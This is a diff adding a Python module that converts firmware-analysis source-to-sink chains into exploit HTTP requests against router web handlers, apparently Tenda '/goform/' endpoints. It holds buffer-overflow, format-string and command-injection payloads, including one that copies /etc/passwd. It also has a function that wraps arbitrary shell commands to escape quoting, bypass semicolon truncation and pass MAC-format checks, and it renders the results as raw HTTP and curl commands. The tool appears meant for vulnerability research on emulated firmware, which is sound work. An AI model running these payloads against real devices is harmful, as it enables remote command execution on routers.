@@ -1,0 +1,338 @@
+"""把 Study 的一条链翻译成可执行的 HTTP PoC（移植自 fwmap 的 poc.py）。
+
+与 fwmap 的差别只在"输入形状"：
+
+- fwmap 的链是 `{function, source_api, source_param, sink, sink_category, guard}`；
+- Study 的链是 `{source: {api, arguments}, sink: {api, arguments, via, sink_category}, guard}`，
+  再叠加本轮的函数名/地址和端点映射。
+
+所以这里先 `adapt_chain()` 把 Study 链拍平成 fwmap 形状，后面的载荷、通道、
+URL 规则全部原样复用：
+
+1. **打哪个 URL**：优先用端点映射里的真实路径；没有就按 Tenda 常见约定
+   `/goform/<函数名>`；
+2. **塞哪个参数**：`source.arguments` 里的字符串（`websGetVar(wp, "list", ...)`
+   -> `list`）；`getenv("HTTP_COOKIE")` 走 Cookie 头；
+3. **塞什么**：bof 递增长串；ci/cmd 用命令注入载荷（含"闭引号 + 换行"，
+   专治 `while (*p != ';')` 截断）；fmt 用 `%08x.` 串。
+"""
+from __future__ import annotations
+
+import re
+import urllib.parse
+
+PAYLOADS: dict[str, list[str]] = {
+    "bof": ["A" * 64, "A" * 200, "A" * 512, "A" * 1024, "A" * 2048],
+    "ci": [";id;", "`id`", "$(id)", "|id",
+           "'\nid\n'", "\nid\n", "'\ncp /etc/passwd /tmp/pwned\n'"],
+    "cmd": [";id;", "`id`", "$(id)", "|id",
+            "'\nid\n'", "\nid\n", "'\ncp /etc/passwd /tmp/pwned\n'"],
+    "fmt": ["%08x." * 8, "%08x." * 32, "%s%s%s%s" * 8],
+}
+DEFAULT_PAYLOAD = ["A" * 512, ";id;"]
+
+REQUEST_ENV_KEYS = {"REQUEST_URI", "QUERY_STRING", "PATH_INFO", "PATH_TRANSLATED",
+                    "CONTENT_TYPE", "HTTP_COOKIE", "HTTP_USER_AGENT", "HTTP_REFERER",
+                    "HTTP_HOST", "HTTP_ACCEPT", "HTTP_ORIGIN"}
+
+WEB_GETTERS = {"websgetvar", "cgiformstring", "web_get_param", "web_get_para",
+               "tpi_web_get_param", "get_web_param", "geturlvalue"}
+
+_HEADER_OF = {
+    "http_cookie": "Cookie",
+    "cookie": "Cookie",
+    "content_type": "Content-Type",
+    "http_user_agent": "User-Agent",
+    "http_referer": "Referer",
+    "http_host": "Host",
+    "http_x_forwarded_for": "X-Forwarded-For",
+}
+
+_RE_GETVAR = re.compile(r'webs?GetVar\s*\(\s*[^,()]+,\s*"([^"]{2,32})"')
+_RE_GETVAL = re.compile(r'GetValue\s*\(\s*"([^"]{2,32})"')
+_RE_APMIB = re.compile(r'apmib_get\s*\(\s*[^,()]+,\s*"([^"]{2,32})"')
+
+
+def payloads(sink_category: str) -> list[str]:
+    return PAYLOADS.get(str(sink_category or "").lower(), DEFAULT_PAYLOAD)
+
+
+def guard_hints(chain: dict) -> dict:
+    """从 guard 片段读出"处理器怎么拼命令"：单引号包裹？分号被截断？"""
+    g = f"{chain.get('guard') or ''} {chain.get('via') or ''}"
+    return {
+        "single_quoted": bool(re.search(r"echo\s+'%s'|'%s'", g)),
+        "semicolon_cut": bool(re.search(r"!=\s*';'|!=\s*\";\"", g)),
+    }
+
+
+def shell_payloads(cmd: str, hints: dict | None = None, prefix: str = "x") -> list[str]:
+    """把任意 shell 命令包成几种能突破常见包装的形态。
+
+    `x'$(cmd)'` 和 `x'\\n cmd \\n'` 是固件里最通用的两种：
+    前者闭引号后直接命令替换，后者靠换行绕过"分号截断"。
+    """
+    hints = hints or {}
+    p = prefix
+    forms = [
+        f"{p}'$({cmd})'",
+        f"{p}'`{cmd}`'",
+        f"{p}'\n{cmd}\n'",
+        f"{p}'\n{cmd}\n",
+        f"{cmd}",
+        f";{cmd};",
+    ]
+    if hints.get("semicolon_cut"):
+        forms = [f for f in forms if not f.startswith(";")]
+    if hints.get("single_quoted"):
+        quoted = [f for f in forms if f.startswith(f"{p}'")]
+        rest = [f for f in forms if not f.startswith(f"{p}'") and f != cmd]
+        forms = quoted + rest
+    return forms
+
+
+def guess_param(chain: dict) -> str:
+    """猜 HTTP 参数名：source_param -> guard 里最后一个取参调用 -> 常见名 -> input。"""
+    param = str(chain.get("source_param") or "").strip()
+    if param:
+        return param
+    guard = str(chain.get("guard") or "").replace("\x00", "\n")
+    guard = re.sub(r"\((?:GhidraScript|HeadlessAnalyzer)\)", " ", guard)
+    guard = re.sub(r"\s+", " ", guard)
+    for pattern in (_RE_GETVAR, _RE_GETVAL, _RE_APMIB):
+        hits = pattern.findall(guard)
+        if hits:
+            return hits[-1]
+    args = str(chain.get("sink_args") or "")
+    for name in ("cmd", "input", "ip", "name"):
+        if name in args:
+            return name
+    return "input"
+
+
+def channel_of(chain: dict) -> tuple[str, str]:
+    """入口通道：form / header / query。选错通道 = 静默打不中。"""
+    api = str(chain.get("source_api") or "").lower()
+    param = str(chain.get("source_param") or "").strip()
+    key = param.lower()
+
+    if "cookie" in key:
+        return "header", "Cookie"
+    if key in _HEADER_OF:
+        return "header", _HEADER_OF[key]
+    if key.startswith("http_"):
+        return "header", key[5:].replace("_", "-").title()
+
+    if "cookie" in api:
+        return "header", "Cookie"
+    match = re.search(r"""getenv\s*\(\s*["']?([A-Za-z_]+)""", str(chain.get("guard") or ""))
+    guard_key = match.group(1).lower() if match else ""
+    if guard_key in _HEADER_OF:
+        return "header", _HEADER_OF[guard_key]
+    if guard_key.startswith("http_"):
+        return "header", guard_key[5:].replace("_", "-").title()
+
+    if key in ("request_uri", "query_string") or "request_uri" in api \
+            or "query_string" in api:
+        return "query", "x"
+    return "form", param
+
+
+def _literal(argument: str) -> str:
+    match = re.search(r'''["']([^"']{1,64})["']''', str(argument or ""))
+    return match.group(1) if match else ""
+
+
+def infer_source_param(chain: dict) -> str:
+    """从 Study 的 `source.arguments` 里取 HTTP 参数名。
+
+    `websGetVar(wp, "list", ...)` 的参数名在第二个实参；`getenv("HTTP_COOKIE")`
+    在第一个；配置类取最后一个字符串。都取不到就看 guard，最后兜底 `input`。
+    """
+    source = chain.get("source") or {}
+    api = str(source.get("api") or "")
+    low = api.lower()
+    args = [str(item) for item in (source.get("arguments") or [])]
+
+    if "getenv" in low:
+        for argument in args:
+            literal = _literal(argument)
+            if literal and (literal.upper().startswith("HTTP_")
+                            or literal.upper() in REQUEST_ENV_KEYS):
+                return literal
+    elif low in WEB_GETTERS:
+        for index in (1, 0):
+            if index < len(args):
+                literal = _literal(args[index])
+                if literal:
+                    return literal
+    else:
+        for argument in reversed(args):
+            literal = _literal(argument)
+            if literal:
+                return literal
+    return guess_param({"guard": chain.get("guard") or ""})
+
+
+def guess_path(function: str, uri: str = "") -> str:
+    """优先用端点映射的真实路径；否则按 Tenda 约定 `/goform/<函数名>`。"""
+    uri = str(uri or "").strip()
+    if uri:
+        if uri.startswith("/"):
+            return uri
+        if "/" in uri:
+            return "/" + uri
+        if "." not in uri:
+            return "/goform/" + uri
+        return "/" + uri
+    return f"/goform/{function}"
+
+
+def adapt_chain(chain: dict, function: str, address: str = "", page_params=None) -> dict:
+    """把 Study 链拍平成 fwmap poc.py 认识的形状。"""
+    source = chain.get("source") or {}
+    sink = chain.get("sink") or {}
+    return {
+        "function": function,
+        "address": address,
+        "source_api": str(source.get("api") or ""),
+        "source_param": infer_source_param(chain),
+        "guard": str(chain.get("guard") or ""),
+        "via": str(sink.get("via") or ""),
+        "sink": str(sink.get("api") or ""),
+        "sink_category": str(sink.get("sink_category") or "bof"),
+        "sink_args": " ".join(str(item) for item in (sink.get("arguments") or [])),
+        "page_params": list(page_params or []),
+        "chain_index": chain.get("chain_index"),
+    }
+
+
+def endpoint_for(mappings: list[dict], function: str, address: str = "") -> dict:
+    """挑这个 handler 的端点。优先 found，其次注册，再其次页面线索。"""
+    best, best_score = None, None
+    for mapping in mappings or []:
+        if not isinstance(mapping, dict):
+            continue
+        same_name = bool(function) and str(mapping.get("handler") or "") == function
+        same_address = (bool(address) and str(mapping.get("handler_address") or "").lower()
+                        == str(address).lower())
+        if not (same_name or same_address):
+            continue
+        uri = str(mapping.get("endpoint") or "")
+        if not uri:
+            continue
+        score = (mapping.get("mapping_status") == "found",
+                 mapping.get("method") == "registration",
+                 str(mapping.get("method") or "").startswith("firmware_page"))
+        if best_score is None or score > best_score:
+            best, best_score = mapping, score
+    if best is None:
+        return {}
+    evidence = best.get("evidence") or {}
+    params = evidence.get("matching_parameters") or []
+    return {"uri": str(best.get("endpoint") or ""), "params": list(params),
+            "mapping": best}
+
+
+def build_requests(chain: dict, endpoint: dict | None = None,
+                   port: int = 80, host: str = "127.0.0.1",
+                   cmd: str | None = None) -> list[dict]:
+    """为一条链生成一组候选请求（每个载荷一条）。"""
+    fn = chain.get("function") or "unknown"
+    uri = (endpoint or {}).get("uri") or chain.get("page_uri") or ""
+    path = guess_path(fn, uri)
+    page_params = (endpoint or {}).get("params") or chain.get("page_params") or []
+    param = (str(chain.get("source_param") or "").strip()
+             or (str(page_params[0]).strip() if page_params else "")
+             or guess_param(chain))
+    category = str(chain.get("sink_category") or "").lower()
+
+    if cmd and category in ("ci", "cmd"):
+        # MAC 类参数通常先过格式校验：不以 MAC 前缀开头的载荷会被直接拒绝。
+        param_name = str(chain.get("source_param") or "").lower()
+        prefix = "00:11:22:33:44:55" if "mac" in param_name else "x"
+        values = shell_payloads(cmd, guard_hints(chain), prefix=prefix)
+    else:
+        values = payloads(category)
+
+    channel, header = channel_of(chain)
+    if channel == "header":
+        param = header
+
+    requests = []
+    for value in values:
+        if channel == "header":
+            path_ = path
+            body = ""
+            headers = {"Host": f"{host}:{port}", header: value,
+                       "Content-Length": "0", "Connection": "close"}
+            method = "GET"
+            desc = f"{header} 头塞 {len(value)} 字节"
+        elif channel == "query":
+            separator = "&" if "?" in path else "?"
+            path_ = f"{path}{separator}{urllib.parse.urlencode({param: value})}"
+            body = ""
+            headers = {"Host": f"{host}:{port}", "Connection": "close"}
+            method = "GET"
+            desc = f"查询串 {param} 塞 {len(value)} 字节"
+        else:
+            path_ = path
+            body = urllib.parse.urlencode({param: value})
+            headers = {"Host": f"{host}:{port}",
+                       "Content-Type": "application/x-www-form-urlencoded",
+                       "Content-Length": str(len(body)),
+                       "Connection": "close"}
+            method = "POST"
+            desc = (f"{param} 塞 {len(value)} 字节 "
+                    f"{'命令注入' if category in ('ci', 'cmd') else '数据'}")
+        requests.append({
+            "function": fn,
+            "sink": chain.get("sink"),
+            "sink_category": category,
+            "param": param,
+            "value": value,
+            "path": path_,
+            "method": method,
+            "host": host,
+            "port": port,
+            "headers": headers,
+            "body": body,
+            "channel": channel,
+            "desc": desc,
+        })
+    return requests
+
+
+def control_request(port: int = 80, host: str = "127.0.0.1") -> dict:
+    """对照组：一个绝对无害的 GET /，用来先确认环境是健康的。"""
+    return {"function": "<control>", "sink": "", "sink_category": "",
+            "param": "", "value": "", "path": "/", "method": "GET",
+            "host": host, "port": port,
+            "headers": {"Host": host, "Connection": "close"},
+            "body": "", "desc": "对照组：无害请求"}
+
+
+def render_http(request: dict) -> bytes:
+    lines = [f"{request['method']} {request['path']} HTTP/1.1"]
+    lines += [f"{key}: {value}" for key, value in request["headers"].items()]
+    head = "\r\n".join(lines) + "\r\n\r\n"
+    return head.encode("utf-8") + (request.get("body") or "").encode("utf-8")
+
+
+def render_curl(request: dict) -> str:
+    headers = " ".join(f'-H "{key}: {value}"' for key, value in request["headers"].items()
+                       if key.lower() != "content-length")
+    value = urllib.parse.quote(request.get("value") or "")
+    return (f'curl -sS -X {request["method"]} '
+            f'"http://{request["host"]}:{request["port"]}{request["path"]}" '
+            f'{headers} --data "{request["param"]}={value}"')
+
+
+def markdown(requests: list[dict], chain: dict) -> str:
+    lines = [f"## `{chain.get('function')}`  {chain.get('source_api')}"
+             f"({chain.get('source_param')}) → {chain.get('sink')}"
+             f"[{chain.get('sink_category')}]", ""]
+    for request in requests:
+        lines.append(f"- {request['method']} `{request['path']}` · {request['desc']}")
+        lines.append(f"  - curl：`{render_curl(request)}`")
+    return "\n".join(lines) + "\n"
